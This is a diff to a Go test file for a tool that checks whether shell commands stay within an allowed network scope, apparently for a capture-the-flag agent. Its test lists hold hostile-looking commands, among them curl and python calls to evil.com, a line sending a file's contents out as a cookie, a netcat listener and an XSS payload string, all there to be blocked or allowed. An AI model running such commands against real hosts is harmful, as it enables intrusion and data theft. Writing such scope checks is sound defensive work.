@@ -4,6 +4,7 @@ import (
 	"context"
 	"net/netip"
 	"strings"
+	"sync/atomic"
 	"testing"
 	"time"
 )
@@ -68,6 +69,7 @@ func TestCommandInScope(t *testing.T) {
 		"curl -s http://localhost:8000/ -H 'Host: evil.com'", // vhost header to an in-scope server
 		"curl -sX POST 127.0.0.1:8000/secret", "curl -s -X POST 127.0.0.1:8000/secret",
 		"curl -s -o page.html http://127.0.0.1:8000/", "wget -qO- http://127.0.0.1:8000",
+		"curl -s -D h -o b http://127.0.0.1:8000/", "curl -sD h 127.0.0.1:8000", "curl --dump-header h 127.0.0.1:8000", // h is a file
 		"nc -z 127.0.0.1 8000", "nc -lvnp 4444", "ping -c 1 localhost", "ping -c1 2130706433",
 		"python3 -m http.server 8000 > server.log 2>&1 &", "nmap -sV -p- 127.0.0.1", "nmap 127.0.0.0/8",
 		"for i in 0 1; do curl -s \"127.0.0.1:8000/api/user?id=$i\"; done",
@@ -103,13 +105,41 @@ func TestCommandOutOfScope(t *testing.T) {
 		"echo $(curl -s evil.com)", "echo `curl -s evil.com`", "bash -c 'curl evil.com'", "sh -lc \"wget evil.com\"",
 		"timeout 5 curl evil.com", "FOO=1 nice -n 5 curl evil.com", "cat <(curl -s evil.com)", "(curl evil.com)",
 		"if curl -s evil.com; then echo y; fi", "eval curl evil.com", "/usr/bin/curl evil.com",
-		"curl -XPOST evil.com",                    // -X's value is glued on, so evil.com is the URL
+		"curl -XPOST evil.com", // -X's value is glued on, so evil.com is the URL
+		"curl -D h evil.com", "curl -Dh evil.com", "curl --dump-header h evil.com", "curl -D evil.com evil.com",
 		"curl -x evil.com:3128 http://127.0.0.1/", // proxy host is a contacted host
 		"nmap 10.0.0.0/24", "nmap 127.0.0.1/0",    // CIDR must sit inside scope
 		"python3 -c \"import urllib.request as u; u.urlopen('http://evil.com')\"",
 		"dig @8.8.8.8 localhost", "dig A evil.com", "dig +short mx evil.com",
 		"python3 - <<'EOF'\nimport urllib.request as u; u.urlopen('http://evil.com')\nEOF", // URL inside a heredoc
 		"cat <<'EOF'\nit's\nEOF\ncurl evil.com",                                            // command after the body
+	} {
+		if err := s.CheckCommand(c); err == nil {
+			t.Errorf("CheckCommand(%q) allowed, want blocked", c)
+		}
+	}
+}
+
+// Quotes nest: inside "$(...)" they belong to the command in there. What such a command contacts is still checked.
+func TestQuotesInsideSubstitutions(t *testing.T) {
+	s := ctf(t)
+	for _, c := range []string{
+		`echo "$u: $(curl -s 127.0.0.1:8000/login --data-urlencode "username=$u" -d 'password=x' | grep 'class="err' )"`,
+		`F="$F$(q "select 1" | sed -E "s/.*\[(.*)\]'.*/\1/")"; echo "len ${#F}"`,
+		"for w in '\"' \"'\" '(' '`' '/' ')' '`'; do g \"q$w\"q; done",
+		`t $'<img src=x onerror=alert(\'XSS\')\n>'`,
+		"echo \"`grep -c \"it's\" a.txt`\" # that's all",
+		"cat > f.py <<'E'\nx = \"$(it's\"\nE\npython3 f.py", "cat <<E\nit's $(grep -c \")\" a.txt)\nE",
+	} {
+		if err := s.CheckCommand(c); err != nil {
+			t.Errorf("CheckCommand(%q) = %v, want allowed", c, err)
+		}
+	}
+	for _, c := range []string{
+		`echo "$(grep ")" a; curl "evil.com")"`, `echo "$(echo "$(curl "evil.com" -d ")")")"`, "echo \"`curl \"evil.com\" -d ')'`\"",
+		"cat <<E\n$(curl evil.com -d \")\")\nE", "cat <<E\n$(date)\nE\ncurl evil.com", `curl -b "s=$(cat c)" evil.com`, `curl -b s=$(cat c) evil.com`,
+		"curl $'evil.com'", "ls # it's\ncurl evil.com", "cat <<'$E'\nx\n$E\ncurl evil.com", `curl 127.0.0.1/#a evil.com`, "echo '$(curl evil.com)'",
+		`echo "$(grep "x" f`, `echo "$(date)`, `echo $'it\'`,
 	} {
 		if err := s.CheckCommand(c); err == nil {
 			t.Errorf("CheckCommand(%q) allowed, want blocked", c)
@@ -159,7 +189,7 @@ func TestWildcardsAndExclusions(t *testing.T) {
 func TestWildcardNamesOpenNoInsideAddress(t *testing.T) {
 	foundMu.Lock()
 	for n, a := range map[string]string{"pub.acme.test": "203.0.114.9", "in.acme.test": "192.168.1.7", "lo.acme.test": "127.0.0.1", "meta.acme.test": "169.254.169.254"} {
-		found[n] = lookup{time.Now(), []netip.Addr{netip.MustParseAddr(a)}}
+		found[n] = lookup{time.Now().Add(time.Minute), []netip.Addr{netip.MustParseAddr(a)}}
 	}
 	foundMu.Unlock()
 	s, _ := Parse("*.acme.test")
@@ -170,6 +200,30 @@ func TestWildcardNamesOpenNoInsideAddress(t *testing.T) {
 	s, _ = Parse("*.acme.test,192.168.0.0/16")
 	if _, hosts := s.Resolve(context.Background(), names...); !strings.Contains(hosts, "192.168.1.7 in.acme.test") {
 		t.Errorf("the user allowed that network: %q", hosts)
+	}
+}
+
+// Programs list hosts that are long gone. One of them must neither hide the live ones nor hold up every command.
+func TestADeadNameHoldsNothingUp(t *testing.T) {
+	was, asked := resolve, atomic.Int32{}
+	defer func() { resolve = was }()
+	resolve = func(ctx context.Context, _, name string) ([]netip.Addr, error) {
+		asked.Add(1)
+		if strings.HasPrefix(name, "dead") {
+			<-ctx.Done()
+			return nil, ctx.Err()
+		}
+		return []netip.Addr{netip.MustParseAddr("192.168.1.9")}, nil // the user named this host: it may be inside
+	}
+	s, _ := Parse("dead1.shop.test,dead2.shop.test,dead3.shop.test,live.shop.test")
+	start := time.Now()
+	for range 3 {
+		if nets, hosts := s.Resolve(context.Background()); len(nets) != 1 || hosts != "192.168.1.9 live.shop.test\n" {
+			t.Fatalf("%v %q", nets, hosts)
+		}
+	}
+	if d := time.Since(start); d > 7*time.Second || asked.Load() != 4 {
+		t.Errorf("three commands waited %s for %d lookups", d, asked.Load())
 	}
 }
 
@@ -235,5 +289,11 @@ func TestLoopback(t *testing.T) {
 	}
 	if (Scope{}).Loopback() {
 		t.Error("an empty scope")
+	}
+	lab := func(p netip.Prefix) bool { return p.Addr().Is4() && p.Addr().As4()[0] == 172 }
+	for list, want := range map[string]bool{"127.0.0.1,172.28.0.0/16": true, "172.28.0.0/16": true, "127.0.0.1,10.0.0.5,172.28.0.0/16": false, "172.28.0.0/16,shop.test": false, "0.0.0.0/0": false} {
+		if sc, err := Parse(list); err != nil || sc.Only(lab) != want {
+			t.Errorf("%s: want %v (%v)", list, want, err)
+		}
 	}
 }
